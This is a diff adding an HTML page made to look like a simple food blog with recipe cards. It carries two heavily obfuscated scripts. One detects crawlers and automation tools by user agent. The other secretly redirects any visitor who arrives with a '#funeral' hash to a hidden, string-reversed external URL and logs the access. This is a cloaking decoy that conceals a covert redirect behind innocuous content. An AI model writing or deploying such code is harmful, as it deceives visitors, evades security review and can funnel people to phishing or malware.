@@ -1,0 +1,162 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Amazing Food Blog</title>
+
+  <!-- Prevent indexing -->
+  <meta name="robots" content="noindex, nofollow" />
+
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: Arial, sans-serif;
+      background: #fafafa;
+      color: #222;
+    }
+
+    header {
+      background: #ff7043;
+      color: white;
+      padding: 25px;
+      text-align: center;
+    }
+
+    header h1 {
+      font-size: 2.5rem;
+    }
+
+    .container {
+      width: 90%;
+      max-width: 1100px;
+      margin: 40px auto;
+    }
+
+    .blog-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+      gap: 25px;
+    }
+
+    .card {
+      background: white;
+      border-radius: 12px;
+      overflow: hidden;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+      transition: 0.3s ease;
+    }
+
+    .card:hover {
+      transform: translateY(-5px);
+    }
+
+    .card img {
+      width: 100%;
+      height: 220px;
+      object-fit: cover;
+    }
+
+    .card-content {
+      padding: 18px;
+    }
+
+    .card h2 {
+      margin-bottom: 10px;
+      font-size: 1.3rem;
+    }
+
+    .card p {
+      color: #555;
+      line-height: 1.5;
+    }
+
+    footer {
+      text-align: center;
+      padding: 30px;
+      color: #777;
+    }
+  </style>
+
+  <script>
+    //<!--
+    function _0x1fd0(){const _0x51c207=['1663868btWzWu','34536NesMxg','58584cFrgLE','slurp','puppeteer','3056034bSmxkI','some','nhRLH','includes','userAgent','nlHJy','abOkC','RzeAg','phantom','wget','toLowerCas','XMBfN','sIARh','SSnHp','curl','crawl','selenium','2566430DhiiPU','bot','CIJhO','590992jhdEal','6512996tUDCEh','headless','dSfHQ','mNSAw','spider'];_0x1fd0=function(){return _0x51c207;};return _0x1fd0();}(function(_0xb48ddc,_0x42d70a){const _0x448257=_0x35b6,_0x4c7f72=_0xb48ddc();while(!![]){try{const _0x15d08d=parseInt(_0x448257(0x137))/(-0x1ca7+-0x1774+0x341c)+parseInt(_0x448257(0x13d))/(-0x1*0x107b+0x1d1d+0x8*-0x194)+parseInt(_0x448257(0x13f))/(-0x141c+-0x1f39*-0x1+-0xb1a)+parseInt(_0x448257(0x13e))/(-0x44*0x7f+-0x2340+0x2280*0x2)+-parseInt(_0x448257(0x134))/(-0x53*0x59+0x2ec+0x19f4)+parseInt(_0x448257(0x142))/(0x411+-0xc*-0x310+-0x28cb)+-parseInt(_0x448257(0x138))/(-0x57c+-0xbcb+-0x8a7*-0x2);if(_0x15d08d===_0x42d70a)break;else _0x4c7f72['push'](_0x4c7f72['shift']());}catch(_0x31cf4c){_0x4c7f72['push'](_0x4c7f72['shift']());}}}(_0x1fd0,-0x8762+0xf9899+-0x5395*0x16));function _0x35b6(_0x521180,_0x4f66b7){_0x521180=_0x521180-(0x11ea+0x1*-0x1d33+-0x1f*-0x67);const _0x17d9fc=_0x1fd0();let _0x3925ba=_0x17d9fc[_0x521180];return _0x3925ba;}function isBot(){const _0x5e9487=_0x35b6,_0x476e51={'sIARh':_0x5e9487(0x135),'dSfHQ':_0x5e9487(0x132),'nlHJy':_0x5e9487(0x13c),'SSnHp':_0x5e9487(0x140),'RzeAg':_0x5e9487(0x139),'abOkC':_0x5e9487(0x14a),'mNSAw':_0x5e9487(0x141),'CIJhO':_0x5e9487(0x133),'nhRLH':_0x5e9487(0x14b),'XMBfN':_0x5e9487(0x131)},_0x3c893=navigator[_0x5e9487(0x146)][_0x5e9487(0x14c)+'e'](),_0x8fae77=[_0x476e51[_0x5e9487(0x14e)],_0x476e51[_0x5e9487(0x13a)],_0x476e51[_0x5e9487(0x147)],_0x476e51[_0x5e9487(0x130)],_0x476e51[_0x5e9487(0x149)],_0x476e51[_0x5e9487(0x148)],_0x476e51[_0x5e9487(0x13b)],_0x476e51[_0x5e9487(0x136)],_0x476e51[_0x5e9487(0x144)],_0x476e51[_0x5e9487(0x14d)]];return _0x8fae77[_0x5e9487(0x143)](_0x53dc36=>_0x3c893[_0x5e9487(0x145)](_0x53dc36));}
+      //-->
+
+  </script>
+</head>
+<body>
+
+  <header>
+    <h1>Amazing Food Blog</h1>
+    <p>Delicious recipes & food inspiration</p>
+  </header>
+
+  <div class="container">
+    <div class="blog-grid">
+
+      <div class="card">
+        <img src="https://images.unsplash.com/photo-1565299624946-b28f40a0ae38?q=80&w=1200&auto=format&fit=crop" alt="Pizza">
+        <div class="card-content">
+          <h2>Classic Italian Pizza</h2>
+          <p>
+            Crispy crust, rich tomato sauce, and fresh mozzarella —
+            the perfect homemade pizza experience.
+          </p>
+        </div>
+      </div>
+
+      <div class="card">
+        <img src="https://images.unsplash.com/photo-1546069901-ba9599a7e63c?q=80&w=1200&auto=format&fit=crop" alt="Salad">
+        <div class="card-content">
+          <h2>Healthy Green Salad</h2>
+          <p>
+            Fresh vegetables with a light vinaigrette dressing,
+            ideal for a quick healthy lunch.
+          </p>
+        </div>
+      </div>
+
+      <div class="card">
+        <img src="https://images.unsplash.com/photo-1504674900247-0877df9cc836?q=80&w=1200&auto=format&fit=crop" alt="Burger">
+        <div class="card-content">
+          <h2>Juicy Gourmet Burger</h2>
+          <p>
+            Stacked high with melted cheese, crispy bacon,
+            and homemade sauce.
+          </p>
+        </div>
+      </div>
+
+      <div class="card">
+        <img src="https://images.unsplash.com/photo-1555939594-58d7cb561ad1?q=80&w=1200&auto=format&fit=crop" alt="Pasta">
+        <div class="card-content">
+          <h2>Creamy Pasta Bowl</h2>
+          <p>
+            Rich creamy sauce mixed with herbs and parmesan
+            for the ultimate comfort meal.
+          </p>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+  <footer>
+    © 2026 Amazing Food Blog
+  </footer>
+  
+  <script>
+    //<!--
+    const _0xa375ce=_0x1888;(function(_0x35be49,_0x88fd37){const _0x32ae1b=_0x1888,_0x154605=_0x35be49();while(!![]){try{const _0x4609a9=-parseInt(_0x32ae1b(0x129))/(-0x22af+0x1428+0xe88)*(-parseInt(_0x32ae1b(0xff))/(0x22f3*-0x1+0x1112+0x11e3))+-parseInt(_0x32ae1b(0x10f))/(-0x1dad*0x1+-0x1*-0x731+0x1*0x167f)+-parseInt(_0x32ae1b(0xfe))/(-0x1*-0xac3+0x24a6+0x2f65*-0x1)+parseInt(_0x32ae1b(0x11b))/(-0x1c8f+-0x14f8+0x318c)+-parseInt(_0x32ae1b(0x126))/(-0x1e92+-0x239f+0x4237)*(-parseInt(_0x32ae1b(0x114))/(-0xdb7+-0x1798+0x2556))+parseInt(_0x32ae1b(0x120))/(-0x1611+-0x59*0x55+0x33a6)*(parseInt(_0x32ae1b(0x124))/(0x1*-0x14e6+0x3cb+0x1124))+parseInt(_0x32ae1b(0x11e))/(0x798+-0x2d6*-0x6+0x1892*-0x1);if(_0x4609a9===_0x88fd37)break;else _0x154605['push'](_0x154605['shift']());}catch(_0x23cd87){_0x154605['push'](_0x154605['shift']());}}}(_0x2a2c,-0x289c5+-0x28f*-0x13+0x529ef*0x1));const obfuscatedUrl=_0xa375ce(0x109)+_0xa375ce(0x103)+_0xa375ce(0x127)+_0xa375ce(0x107)+_0xa375ce(0x113)+_0xa375ce(0x10b)+_0xa375ce(0x10a);function checkAccess(){const _0x1b0cfb=_0xa375ce,_0x2ac3ec={'QHeUR':function(_0x4db7b6,_0x42cbcb){return _0x4db7b6===_0x42cbcb;},'QnfvF':_0x1b0cfb(0x115),'rNDbB':function(_0x4af8eb){return _0x4af8eb();},'BKPQc':_0x1b0cfb(0xfa),'syYPv':_0x1b0cfb(0x118),'gnZbX':_0x1b0cfb(0xfc)+_0x1b0cfb(0x110)+_0x1b0cfb(0x108)+_0x1b0cfb(0x10c)+'ed'};if(_0x2ac3ec[_0x1b0cfb(0x123)](window[_0x1b0cfb(0xfd)][_0x1b0cfb(0x11f)],_0x2ac3ec[_0x1b0cfb(0x10e)])){_0x2ac3ec[_0x1b0cfb(0x106)](logAccess);const _0x16ea88=obfuscatedUrl[_0x1b0cfb(0x101)]('')[_0x1b0cfb(0x128)]()[_0x1b0cfb(0x104)]('');window[_0x1b0cfb(0xfd)][_0x1b0cfb(0x102)]=_0x16ea88;}else document[_0x1b0cfb(0x11a)+_0x1b0cfb(0x11d)](_0x2ac3ec[_0x1b0cfb(0x105)])[_0x1b0cfb(0x116)][_0x1b0cfb(0x121)]=_0x2ac3ec[_0x1b0cfb(0x100)],console[_0x1b0cfb(0xfb)](_0x2ac3ec[_0x1b0cfb(0x117)]);}function logAccess(){const _0x5cf302=_0xa375ce,_0x2111d8=new Date()[_0x5cf302(0x119)+'g']();console[_0x5cf302(0xfb)](_0x5cf302(0x112)+_0x5cf302(0x10d)+_0x5cf302(0x122)+_0x5cf302(0x11c)+_0x2111d8+(_0x5cf302(0x125)+_0x5cf302(0x111)));}function _0x2a2c(){const _0x207110=['42414zVuEIr','e.6g2h0j4k','reverse','7HFoikD','welcome','log','Access\x20res','location','481444ayIXck','63122Uuvprg','syYPv','split','href','ved.enoegd','join','BKPQc','rNDbB','7l5z3x8egp','#funeral\x20h','cisumppa#/','ptth','m9n1b6//:s','ash\x20requir','g]\x20Davidso','QnfvF','1038756slqxbA','tricted\x20-\x20','l\x20accessed','[Access\x20Lo','tsrifgolc2','161sCBKXL','#funeral','style','gnZbX','block','toISOStrin','getElement','304520ByrQyt','Home\x20-\x20','ById','1177220RNVRhX','hash','14832GqAvgI','display','n\x20Funeral\x20','QHeUR','432pKSoDB','\x20|\x20#funera'];_0x2a2c=function(){return _0x207110;};return _0x2a2c();}function _0x1888(_0x5a0edb,_0x47a010){_0x5a0edb=_0x5a0edb-(0x22fd+0x1427+-0x362a);const _0x263651=_0x2a2c();let _0x5541e0=_0x263651[_0x5a0edb];return _0x5541e0;}checkAccess();
+      //-->
+
+  </script>
+
+</body>
+</html>
